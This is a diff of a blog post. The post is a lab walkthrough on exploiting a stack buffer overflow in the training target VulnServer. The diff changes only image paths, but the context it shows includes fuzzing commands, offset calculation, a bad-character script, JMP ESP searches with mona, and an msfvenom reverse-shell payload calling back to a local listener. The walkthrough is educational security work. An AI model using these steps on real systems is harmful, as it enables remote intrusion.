@@ -4,7 +4,7 @@ date: 2026-05-28 00:00:00 +0000
 categories: [Low Level, x86Windows]
 tags: [Buffer Over Flow]
 image:
-  path: ../assets/img/POST(1)/thumb.jpg
+  path: ../assets/img/3cee5ec3-fce3-42c1-8644-65a8af1b7f1f/thumb.jpg
   alt: BOF
 ---
 
@@ -24,7 +24,7 @@ Stack of the Memory Used as Temporary Storage To Save Functions and Variable Tha
 
 . _**EIP is The Most Important Part It Works as the Future Map of Memory Addresses That Instructs What Will happen The Next Step, If We Can OverWrite It To a Memory Address That Will Execute Maliciuos Code So We Can get a Shell**_ 
 
-![StackExplained](../assets/img/POST(1)/stack.png)
+![StackExplained](../assets/img/3cee5ec3-fce3-42c1-8644-65a8af1b7f1f/stack.png)
 *Stack Explained*
 
 ### Tools :
@@ -42,10 +42,10 @@ Open as Admin Because the Program We Will Open Will Be Opened as Admin Too (Open
 
 Then Click Attach and Choose the .EXE VulnerableServer
 
-![Step1](../assets/img/POST(1)/step1.png)
+![Step1](../assets/img/3cee5ec3-fce3-42c1-8644-65a8af1b7f1f/step1.png)
 *File > Attach*
 
-![Step2](../assets/img/POST(1)/step2.png)
+![Step2](../assets/img/3cee5ec3-fce3-42c1-8644-65a8af1b7f1f/step2.png)
 *Choose VulnServer*
 
 ## Detection :
@@ -56,7 +56,7 @@ Then Click Attach and Choose the .EXE VulnerableServer
 
     That is VulnServer Which If You Connected To The Machine, It Will Give You Options and You Enter `Option <VALUE>` . So We Can Test Spiking on This With The Command `generic_send_tcp`
 
-    ![ConnectionVulnServer](../assets/img/POST(1)/c1.png)
+    ![ConnectionVulnServer](../assets/img/3cee5ec3-fce3-42c1-8644-65a8af1b7f1f/c1.png)
     *Command [Value]*
 
     ```shell
@@ -80,12 +80,12 @@ Then Click Attach and Choose the .EXE VulnerableServer
 
     For Example, **STATS Function** Doesn't Threw Any Error or Crash All Connection Exit Codes Were 0 (Successful)
 
-    ![noErrors](../assets/img/POST(1)/noerrors.png)
+    ![noErrors](../assets/img/3cee5ec3-fce3-42c1-8644-65a8af1b7f1f/noerrors.png)
     *All Good*
 
     But, **TRUN Function** Was _Vulnerable_ Because the Error Threw `Access Violation` BOF
 
-    ![Error](../assets/img/POST(1)/error.png)
+    ![Error](../assets/img/3cee5ec3-fce3-42c1-8644-65a8af1b7f1f/error.png)
     *Okay, We Got an Error*
 
     and You Will See That 
@@ -150,14 +150,14 @@ Then Click Attach and Choose the .EXE VulnerableServer
     ./zzz.py -ip 192.168.1.3 -port 9999 -strbsend 'TRUN /.:/' -v
     ```
 
-    ![FuzzScript](../assets/img/POST(1)/fuzzscript.png)
+    ![FuzzScript](../assets/img/3cee5ec3-fce3-42c1-8644-65a8af1b7f1f/fuzzscript.png)
     *Fuzzing For it*
 
     When It Reached 2489 Bytes Sent, I Saw the Immunity Debugger and The Program Crashed `Access Violation`
 
     If, We Went Back To Say What is the EIP Value We Will See
 
-    ![CrashEIP](../assets/img/POST(1)/crashEIP.png)
+    ![CrashEIP](../assets/img/3cee5ec3-fce3-42c1-8644-65a8af1b7f1f/crashEIP.png)
     *Crashed the Program*
     
     ```
@@ -205,12 +205,12 @@ Then Click Attach and Choose the .EXE VulnerableServer
     ./send_payload.py -ip 192.168.1.3 -p 9999 -msf "TRUN /.:/$(/usr/share/metasploit-framework/tools/exploit/pattern_create.rb -l 2489)"
     ```
 
-    ![Sent](../assets/img/POST(1)/sent.png)
+    ![Sent](../assets/img/3cee5ec3-fce3-42c1-8644-65a8af1b7f1f/sent.png)
     *Sending the MSF Generated Payload*
 
     the EIP was **`386F4337`**
 
-    ![OFFSET](../assets/img/POST(1)/gotoffset.png)
+    ![OFFSET](../assets/img/3cee5ec3-fce3-42c1-8644-65a8af1b7f1f/gotoffset.png)
     *EIP Value After Sending the Payload*
 
     To Get the Exact 0xOFFSET We Will Another MSF Tool Which Will Find the OFFSET not Creating It Specifying the EIP in That Time
@@ -221,7 +221,7 @@ Then Click Attach and Choose the .EXE VulnerableServer
 
     and It Was **`2003`**
 
-    ![EXACTOFFSET](../assets/img/POST(1)/offset.png)
+    ![EXACTOFFSET](../assets/img/3cee5ec3-fce3-42c1-8644-65a8af1b7f1f/offset.png)
     *We Got the Exact Offset*
 
     > **That Means To Reach The EIP From Buffer There 2003 Bytes Long + (386F4337) Hex Chars = 2003 + 4 = 2007** 
@@ -234,7 +234,7 @@ Then Click Attach and Choose the .EXE VulnerableServer
     ('A' * 2003) + ('v' * 4)
     ```
     
-    ![YesTrue](../assets/img/POST(1)/yestrue.png) 
+    ![YesTrue](../assets/img/3cee5ec3-fce3-42c1-8644-65a8af1b7f1f/yestrue.png) 
     *We Controlled the EIP Value*
 
 ## Exploitation :
@@ -269,7 +269,7 @@ After You Have Determined the Exact Offset That After It With 4 bytes It Will Ov
     
     I Hope You Got it .
 
-    ![YesTrue](../assets/img/POST(1)/confused.gif) 
+    ![YesTrue](../assets/img/3cee5ec3-fce3-42c1-8644-65a8af1b7f1f/confused.gif) 
     *A bit Confusion, I Know*
 
 3. **Generate & Execute Shell Code (ESP Space)** 
@@ -296,15 +296,15 @@ socketUse.send(b'TRUN /.:/' + badchars)
 print('[+] Bad Chars Sent Go and See the Debugger')
 ```
 
-![YesTrue](../assets/img/POST(1)/badchars1.png)
+![YesTrue](../assets/img/3cee5ec3-fce3-42c1-8644-65a8af1b7f1f/badchars1.png)
 *Send The Gift*
 
-![YesTrue](../assets/img/POST(1)/badchars.png)
+![YesTrue](../assets/img/3cee5ec3-fce3-42c1-8644-65a8af1b7f1f/badchars.png)
 *See the Gift*
 
 I Saw There is Not Bytes Gone ... That's Good and Straight Forward
 
-![YesTrue](../assets/img/POST(1)/no.png)
+![YesTrue](../assets/img/3cee5ec3-fce3-42c1-8644-65a8af1b7f1f/no.png)
 *nothing*
 
 Now, We Must Get a `.dll File` With `ASLR Off` and We Will use mona.py Module That Will Throw ESP Memory Addresses To Us .
@@ -313,31 +313,31 @@ Module-Repo: [https://github.com/corelan/mona](https://github.com/corelan/mona)
 
 Put the Module in: C:\Program Files (x86)\Immunity Inc\Immunity Debugger\PyCommands
 
-![YesTrue](../assets/img/POST(1)/monaplace.png)
+![YesTrue](../assets/img/3cee5ec3-fce3-42c1-8644-65a8af1b7f1f/monaplace.png)
 *Path*
 
 * * *
 
 In Immunity on the Bottom You Will Find a Bar, Type in `!mona modules` It Will Scan .dll files and Give You Memory Protection Status
 
-![](../assets/img/POST(1)/mona.png)
+![](../assets/img/3cee5ec3-fce3-42c1-8644-65a8af1b7f1f/mona.png)
 
 We Will Find a Dll File name essfunc Which Has No Memory Protections Enabled (Not Compiled Through)
 
-![](../assets/img/POST(1)/dll.png)
+![](../assets/img/3cee5ec3-fce3-42c1-8644-65a8af1b7f1f/dll.png)
 *Dll file*
 
 So, Know We Want To find `JMP ESP` Which in Machine Code `\xFF\xE4`
 
-![](../assets/img/POST(1)/jmp.png)
+![](../assets/img/3cee5ec3-fce3-42c1-8644-65a8af1b7f1f/jmp.png)
 *Machine Code*
 
 We Will Type `!mona find -s "\xff\xe4" -m essfunc.dll` -m Module -s String
 
-![](../assets/img/POST(1)/res.png)
+![](../assets/img/3cee5ec3-fce3-42c1-8644-65a8af1b7f1f/res.png)
 *Result*
 
-![](../assets/img/POST(1)/check.png)
+![](../assets/img/3cee5ec3-fce3-42c1-8644-65a8af1b7f1f/check.png)
 *Just Checking*
 
 **Those are the Memory Return Addresses !!**
@@ -352,12 +352,12 @@ We Will Use Metasploit Tool (msfvenom) To Generate the Shellcode Windows x86 Rev
 msfvenom -p windows/shell_reverse_tcp LHOST=192.168.1.5 LPORT=818 EXITFUNC=thread -f python -a x86 -b '\x00'
 ```
 
-![](../assets/img/POST(1)/msfvenom.png)
+![](../assets/img/3cee5ec3-fce3-42c1-8644-65a8af1b7f1f/msfvenom.png)
 *msfvenom*
 
 Now, Open the Local Port You Specified in the Payload For me is `818`
 
-![](../assets/img/POST(1)/open.png)
+![](../assets/img/3cee5ec3-fce3-42c1-8644-65a8af1b7f1f/open.png)
 *netcat*
 
 But, There is Another Thing You Put Before the Shell Code with is **`NOP`** (No Operation) It Just Instructs Your CPU To Do Nothing. We Use it For Buffer Over flow Just Like an Extra MeaningLess Padding if Something Slightly Happened in ESP Return Memory Address . 
@@ -428,15 +428,15 @@ print(f'[{colored("+", "green")}] {colored("I Think You Got Shell Now", "magenta
 
 Fire the Exploit 🔥
 
-![](../assets/img/POST(1)/fire.png)
+![](../assets/img/3cee5ec3-fce3-42c1-8644-65a8af1b7f1f/fire.png)
 *Don't Think, We Got it*
 
 and It Happened, We got the Reverse Shell
 
-![](../assets/img/POST(1)/end.png)
+![](../assets/img/3cee5ec3-fce3-42c1-8644-65a8af1b7f1f/end.png)
 *Reverse Shell*
 
-![](../assets/img/POST(1)/cris.gif)
+![](../assets/img/3cee5ec3-fce3-42c1-8644-65a8af1b7f1f/cris.gif)
 
 I Hope You Understood Buffer overFlows
 
